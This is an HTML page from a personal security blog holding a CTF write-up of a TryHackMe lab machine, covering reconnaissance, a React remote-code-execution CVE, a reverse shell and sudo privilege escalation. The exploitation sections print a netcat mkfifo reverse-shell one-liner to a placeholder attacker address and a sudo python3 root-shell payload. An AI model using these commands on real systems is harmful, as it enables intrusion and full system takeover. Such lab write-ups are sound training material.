@@ -1,0 +1,152 @@
+<!DOCTYPE html>
+<html lang="en" class="dark scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>THM: Corp Website (2026) — Writeup | 0xOGH</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet" />
+
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+            mono: ['JetBrains Mono', 'monospace']
+          }
+        }
+      }
+    };
+  </script>
+
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/styles/atom-one-dark.min.css" />
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+
+  <link rel="stylesheet" href="../assets/css/style.css" />
+</head>
+<body class="antialiased selection:bg-emerald-500/30 selection:text-emerald-200 min-h-screen flex flex-col">
+
+  <!-- Image Lightbox Modal -->
+  <div id="image-lightbox" onclick="closeLightbox()" class="fixed inset-0 z-50 hidden bg-black/90 backdrop-blur-sm flex items-center justify-center p-4 cursor-zoom-out">
+    <img id="lightbox-img" src="" alt="Screenshot" class="max-w-full max-h-[92vh] rounded-xl border border-slate-700 shadow-2xl" />
+  </div>
+
+  <!-- Navigation Header -->
+  <header class="sticky top-0 z-40 border-b border-slate-800/80 bg-[#090d16]/85 backdrop-blur-md">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+      <div class="flex items-center justify-between h-16">
+        <a href="../index.html" class="flex items-center gap-2.5 group">
+          <div class="w-9 h-9 rounded-lg bg-emerald-500/10 border border-emerald-500/30 flex items-center justify-center text-emerald-400 font-mono font-bold group-hover:bg-emerald-500/20 transition">
+            &gt;_
+          </div>
+          <div>
+            <span class="font-mono font-bold text-slate-100 tracking-tight text-base sm:text-lg">0xOGH</span>
+            <span class="hidden md:inline-block text-xs font-mono text-emerald-400 ml-2 px-2 py-0.5 rounded-full bg-emerald-500/10 border border-emerald-500/20">
+              root@0xOGH:~#
+            </span>
+          </div>
+        </a>
+
+        <nav class="hidden md:flex items-center gap-6 text-sm font-medium text-slate-300">
+          <a href="../index.html#skills" class="hover:text-emerald-400 transition">Skills &amp; Arsenal</a>
+          <a href="../writeups.html" class="text-emerald-400 font-semibold transition flex items-center gap-1.5">
+            Writeups
+            <span id="nav-writeup-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-emerald-500/15 text-emerald-400 border border-emerald-500/30 rounded-md">0</span>
+          </a>
+          <a href="../index.html#blog" class="hover:text-cyan-400 transition flex items-center gap-1.5">
+            Blog &amp; Research
+            <span id="nav-blog-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-slate-800 text-cyan-400 rounded-md">0</span>
+          </a>
+          <a href="../index.html#contact" class="hover:text-emerald-400 transition">Contact</a>
+        </nav>
+
+        <button id="mobile-menu-btn" onclick="toggleMobileMenu()" class="md:hidden p-2 rounded-lg text-slate-300 hover:bg-slate-800 border border-slate-800" aria-label="Toggle Menu">
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"/></svg>
+        </button>
+      </div>
+
+      <div id="mobile-menu" class="hidden md:hidden pb-4 pt-2 border-t border-slate-800/80 space-y-2">
+        <a href="../index.html#skills" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Skills &amp; Arsenal</a>
+        <a href="../writeups.html" class="block px-3 py-2 rounded-lg text-sm text-emerald-400 font-semibold bg-slate-900">CTF &amp; Lab Writeups</a>
+        <a href="../index.html#blog" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Security Blog</a>
+        <a href="../index.html#contact" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Contact &amp; Socials</a>
+      </div>
+    </div>
+  </header>
+
+  <main class="flex-1 py-10 sm:py-14">
+    <div class="max-w-4xl mx-auto px-4 sm:px-6 lg:px-8">
+
+      <div class="mb-6 flex items-center justify-between">
+        <a href="../writeups.html" class="inline-flex items-center gap-2 text-xs font-mono text-slate-400 hover:text-emerald-400 transition">
+          <span>&larr; Back to All Writeups</span>
+        </a>
+        <span class="text-xs font-mono text-slate-500">Click any screenshot to zoom</span>
+      </div>
+
+      <article class="rounded-2xl bg-[#0f172a]/90 border border-slate-800 shadow-2xl overflow-hidden">
+        <div class="px-6 sm:px-10 pt-8 pb-6 border-b border-slate-800/80 bg-slate-900/40">
+          <div class="flex flex-wrap items-center gap-2.5 mb-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-rose-500/10 text-rose-400 border border-rose-500/30">
+              TryHackMe
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-slate-800 text-emerald-400">
+              ● Easy
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-cyan-400 border border-slate-800">
+              Linux
+            </span>
+          </div>
+
+          <h1 class="text-2xl sm:text-4xl font-extrabold text-white leading-tight">
+            Corp Website (2026) &ndash; (TryHackMe)
+          </h1>
+
+          <div class="flex flex-wrap items-center gap-3 mt-4 text-xs font-mono text-slate-400">
+            <span>2026-12-04</span>
+            <span>•</span>
+            <span>5 min read</span>
+            <span>•</span>
+            <span>Author: 0xOGH</span>
+          </div>
+
+          <div class="flex flex-wrap gap-2 mt-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#TryHackMe</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Web</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Reverse-Shell</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Linux-PrivEsc</span>
+          </div>
+        </div>
+
+        <div id="article-content" class="px-6 sm:px-10 py-8 markdown-body">
+<h1 id="42ca9aee-de73-8071-8f37-c59b2b3f6072" class="" dir="auto"><strong>Introduction</strong></h1><p id="42ca9aee-de73-809a-996e-ea5f852cfc6e" class="" dir="auto">Welcome to my first Capture The Flag (CTF) writeup under <strong>0xOGH</strong>. In this report, I document the process of compromising the</p><p id="42ca9aee-de73-8011-ab40-d1c96b90e5e1" class="" dir="auto">“Corp WebSite” machine on <a href="https://tryhackme.com/room/lafb2026e7">TryHackMe</a>.</p><p id="42ca9aee-de73-8076-88b3-c2d1ae432933" class="" dir="auto">The objective of this assessment was to perform enumeration, identify vulnerabilities, exploit the target, escalate privileges, and retrieve both user and root flags while documenting the methodology used throughout the engagement.</p><h1 id="42ca9aee-de73-80d6-ba84-ed741f758c94" class="" dir="auto"><strong>Initial Access</strong></h1><p id="42ca9aee-de73-80f4-ab14-dac01b9111b1" class="" dir="auto">The machine initially directed me to a web application running on port <strong>3000</strong>.</p><figure id="42ca9aee-de73-807c-ba44-fbf7f49771a0" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*aCq-sxfhN9Hst5Fq-CAszw.png" dir="ltr"><img src="https://miro.medium.com/v2/resize:fit:742/1*aCq-sxfhN9Hst5Fq-CAszw.png"/></figure><h1 id="42ca9aee-de73-80bd-b0ee-eada447f39d7" class="" dir="auto"><strong>Reconnaissance &amp; Enumeration</strong></h1><p id="42ca9aee-de73-8022-915d-ea64ad53e779" class="" dir="auto">Since the web application did not expose any obvious attack surface, I moved to the reconnaissance phase and performed an Nmap scan to identify additional open ports and running services.</p><blockquote id="42ca9aee-de73-80ac-b80a-e624f213b286" class="" dir="auto"><em><strong>n</strong></em><em>map -sV -Pn -sC 10.130.167.8</em></blockquote><p id="42ca9aee-de73-80ce-91ff-efcb5159576a" class="" dir="auto">Press enter or click to view image in full sizeNmap scan results</p><figure id="42ca9aee-de73-80d2-8144-f72f5a14fc64" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*qErC0fKPrabRW_Vp17XLlw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*qErC0fKPrabRW_Vp17XLlw.png"/><figcaption>Nmap scan results</figcaption></figure><p id="42ca9aee-de73-80e5-becd-d06052f27728" class="" dir="auto">Although the scan revealed several services, nothing immediately appeared vulnerable. I then proceeded with content discovery using tools such as <strong>ffuf</strong>, <strong>Gobuster</strong>, and <strong>Dirsearch</strong> to identify hidden directories and files.</p><p id="42ca9aee-de73-80e1-8c05-e05156e913af" class="" dir="auto">In addition, I manually reviewed the page source and JavaScript files searching for potential attack vectors. During this process, the only interesting finding was the <em><strong>/_next/static/chunks/fd5f064b2a3f9309.js </strong></em>endpoint, which appeared worth investigating further.</p><h1 id="42ca9aee-de73-802a-80ab-cb487d036041" class="" dir="auto"><strong>Vulnerability Discovery</strong></h1><p id="42ca9aee-de73-8009-9cbe-c78ca04aea57" class="" dir="auto">During manual reconnaissance, I identified that the application was using <strong>React Package version (</strong>19.3.0-canary-52684925–20251110<strong>)</strong>, which is vulnerable to <strong>CVE-2025–55182</strong>.</p><p id="42ca9aee-de73-8042-88f2-e30ed2edd052" class="" dir="auto">After researching the vulnerability and testing the affected functionality, I confirmed that it could be exploited to achieve <strong>Remote Code Execution (RCE)</strong> on the target machine.</p><h1 id="42ca9aee-de73-80c0-9d1b-dcbf96b470e0" class="" dir="auto"><strong>Exploitation</strong></h1><p id="42ca9aee-de73-8003-93ce-d5b0f6b638cc" class="" dir="auto">After confirming the vulnerability, I searched for a public Proof of Concept (PoC) exploit for <strong>CVE-2025–55182</strong>. During this process, I discovered a <strong><a href="https://ankur-gautam.gitbook.io/writeups/cve/react2shell-cve-2025-55182">Malicios Json Payload</a></strong></p><p id="42ca9aee-de73-80b4-a757-d5cad9898896" class="" dir="auto">Using this PoC as a reference, I crafted a malicious POST request targeting the vulnerable endpoint.</p><p id="42ca9aee-de73-8001-8c4f-faa30a9dab23" class="" dir="auto">To verify command execution, I executed the <code>id</code> command through the exploit. The server responded with the user <code>daniel</code>, confirming successful Remote Code Execution.</p><p id="42ca9aee-de73-8023-bdc9-d2cda412bfaf" class="" dir="auto">Successful RCE via id Command</p><figure id="42ca9aee-de73-80a8-819c-fe5c8aae46fe" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:596/1*-TlHZCyjb1dwLrdIpBEHRg.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:596/1*-TlHZCyjb1dwLrdIpBEHRg.png"/><figcaption>Successful RCE via id Command</figcaption></figure><h1 id="42ca9aee-de73-802b-9d5e-c96c0a12308b" class="" dir="auto"><strong>Reverse Shell</strong></h1><p id="42ca9aee-de73-8067-9e03-e0ae6aab24e5" class="" dir="auto">After confirming command execution, I replaced the payload with a reverse shell command to obtain interactive access to the target system.</p><pre id="42ca9aee-de73-8029-8a8d-e827c6560479" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2&gt;&amp;1|nc my_ip 4444 &gt;/tmp/f</code></pre><p id="42ca9aee-de73-8041-8c4e-c3be4f7b3b29" class="" dir="auto">After sending the payload and setting up a Netcat listener on port <strong>4444</strong>, I successfully received a reverse shell connection from the target machine.</p><p id="42ca9aee-de73-80af-9cd6-daafc15289ff" class="" dir="auto">Reverse Shell Connection</p><figure id="42ca9aee-de73-8039-ad3b-dc7e9e2d3642" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:576/1*UxlxaELFlu4T6o1Jc2XOcQ.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:576/1*UxlxaELFlu4T6o1Jc2XOcQ.png"/><figcaption>Reverse Shell Connection</figcaption></figure><h1 id="42ca9aee-de73-8052-aeb5-cc5a97cd43b4" class="" dir="auto"><strong>User Flag</strong></h1><p id="42ca9aee-de73-80d3-ba29-ca2293b9c723" class="" dir="auto">With shell access established, I began post-exploitation enumeration and navigated through the system files. During this phase, I located the <code>user.txt</code> file and successfully retrieved the user flag.</p><p id="42ca9aee-de73-807f-8ead-c3da7b9fe268" class="" dir="auto">user flag</p><figure id="42ca9aee-de73-80d9-8789-f8157032be43" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:582/1*IVwLEtmSutNL43WGp82IXQ.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:582/1*IVwLEtmSutNL43WGp82IXQ.png"/><figcaption>user flag</figcaption></figure><h1 id="42ca9aee-de73-806b-bd4b-f013fab7a6b2" class="" dir="auto"><strong>Privilege Escalation</strong></h1><p id="42ca9aee-de73-80e4-9f7b-c43031614204" class="" dir="auto">After obtaining the user flag, I moved on to privilege escalation in order to gain root access.</p><p id="42ca9aee-de73-80eb-abb1-c78c8b1fb398" class="" dir="auto">I started with standard enumeration techniques, including checking Linux capabilities using:</p><pre id="42ca9aee-de73-801a-bb2d-ec2a05168071" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">getcap -r / 2&gt;/dev/null</code></pre><p id="42ca9aee-de73-808e-8c61-dcd563564005" class="" dir="auto">and searching for SUID binaries using:</p><pre id="42ca9aee-de73-80f4-8108-eed0c233736d" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">find / -perm 4000 -type f 2&gt;/dev/null</code></pre><p id="42ca9aee-de73-8054-bf31-f27d8347acda" class="" dir="auto">However, neither revealed an immediate privilege escalation vector. I then inspected Sudo privileges using:</p><pre id="42ca9aee-de73-8022-b7c7-ffdba7acc5c6" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">sudo -l</code></pre><p id="42ca9aee-de73-80de-84ec-f3e6fc3d4cba" class="" dir="auto">which revealed a potentially dangerous misconfiguration.</p><p id="42ca9aee-de73-80e1-a945-c8bc32b7da2e" class="" dir="auto">Sudo Output</p><figure id="42ca9aee-de73-8085-b8e5-d48813c6aac4" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:703/1*gS1KJOs2fr9HamBxw691Sw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:703/1*gS1KJOs2fr9HamBxw691Sw.png"/><figcaption>Sudo Output</figcaption></figure><p id="42ca9aee-de73-80f2-b2de-d2188d3cdef9" class="" dir="auto">From the Sudo output, I identified a binary that could be executed with elevated privileges. I cross-referenced the binary with <a href="https://gtfobins.org/">GTFOBins</a> and found a suitable privilege escalation technique.</p><p id="42ca9aee-de73-80aa-af60-dcdb76519d2f" class="" dir="auto">Using the following payload:</p><pre id="42ca9aee-de73-801c-ab8f-c42b6a672443" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">sudo /usr/bin/python3 -c &#x27;import os; os.setuid(0); os.execl(&quot;/bin/sh&quot;, &quot;sh&quot;)&#x27;</code></pre><p id="42ca9aee-de73-8030-b0f2-ef261d850aa8" class="" dir="auto">I successfully escalated privileges to root. After gaining root access, I navigated to <code>/root</code> and retrieved the <code>root.txt</code> flag.</p><p id="42ca9aee-de73-80cb-888a-c0442b2c5012" class="" dir="auto">Press enter or click to view image in full sizeRoot Flag</p><figure id="42ca9aee-de73-80fd-8860-eb5bcb0e91ab" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*OywRQuSIaFoa1fscQVn-LA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*OywRQuSIaFoa1fscQVn-LA.png"/><figcaption>Root Flag</figcaption></figure><p id="42ca9aee-de73-80ec-8d3e-d0314b8b55b2" class="" dir="auto">Through this challenge, I gained practical experience in reconnaissance, web exploitation, reverse shells, and Linux privilege escalation techniques.</p><p id="42ca9aee-de73-803a-af42-cb43fb231c4f" class="" dir="auto">Thanks for reading! I really appreciate your time and attention. Don’t forget to subscribe for more content and updates!</p>
+        </div>
+      </article>
+
+      <div class="mt-8 flex items-center justify-between">
+        <a href="../writeups.html" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-emerald-500/50 hover:text-emerald-400 transition">
+          &larr; All Writeups
+        </a>
+        <a href="#top" onclick="window.scrollTo({top:0,behavior:'smooth'});return false;" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-cyan-500/50 hover:text-cyan-400 transition">
+          &uarr; Back to Top
+        </a>
+      </div>
+    </div>
+  </main>
+
+  <footer class="border-t border-slate-800/80 py-8 bg-[#070a11]">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 flex flex-col sm:flex-row items-center justify-between gap-4 text-xs text-slate-500 font-mono">
+      <div>&copy; <span id="year"></span> 0xOGH. Built for Offensive Security &amp; Research.</div>
+      <a href="../writeups.html" class="hover:text-emerald-400 transition">Writeups Archive</a>
+    </div>
+  </footer>
+
+  <script src="../assets/js/data.js"></script>
+  <script src="../assets/js/main.js"></script>
+</body>
+</html>
